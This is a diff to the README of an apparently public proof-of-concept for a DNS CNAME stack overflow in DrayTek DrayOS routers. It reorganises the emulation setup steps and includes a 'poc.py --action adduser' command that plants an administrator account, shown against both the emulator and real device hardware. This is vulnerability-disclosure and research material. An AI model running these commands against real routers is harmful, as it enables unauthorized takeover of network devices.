@@ -191,9 +191,13 @@ The PoC in this repository uses the DrayTek Vigor2962 firmware version 4.4.6.3 a
 
 The PoC modifies persistent configuration; use a fresh emulation image for repeated rounds.
 
-**Start the emulation**
+The emulation bundle, host requirements, debug access and platform notes are documented in [RUN_2962_EMU.md](artifacts/RUN_2962_EMU.md).
+
+**Terminal 1 — start the emulation**
 
 ```sh
+git clone https://github.com/yikesoftware/draytek_drayos_dns_cname_stack_overflow.git
+cd draytek_drayos_dns_cname_stack_overflow
 cd artifacts
 tar -xzf vigor2962_emu.tar.gz
 cd vigor2962_emu
@@ -201,9 +205,15 @@ sudo ./network-init.sh up
 ./run.sh
 ```
 
-Wait two to three minutes for the vendor Linux and the inner DrayOS to boot. The emulation bundle, debug access and platform notes are documented in [RUN_2962_EMU.md](artifacts/RUN_2962_EMU.md).
+`./run.sh` attaches the QEMU console and keeps running; leave this terminal open. Wait two to three minutes for the vendor Linux and the inner DrayOS to boot.
 
-**Add an administrator account**
+**Terminal 2 — add an administrator account**
+
+Open a second terminal, change to the cloned repository root (the directory containing this README), and verify that WAN1 is reachable. The ping must succeed before continuing:
+
+```sh
+sudo ip netns exec v2962-test ping -c 1 192.168.102.15
+```
 
 The bundled `rootfs.img` already has WAN1 configured as `192.168.102.15/24`. When `--source-ip` is omitted, the kernel selects the source IP from the route to the target; pass `--source-ip` only to override it.
 
@@ -236,9 +246,10 @@ sudo ip netns exec v2962-test telnet 192.168.102.15
 
 ### 4.2 Real Device Hardware
 
-**Add an administrator account**
+From the repository root:
 
 ```sh
+cd poc
 sudo python3 ./poc.py --platform cavium --action adduser --target-ip <WAN1_IP>
 ```
 
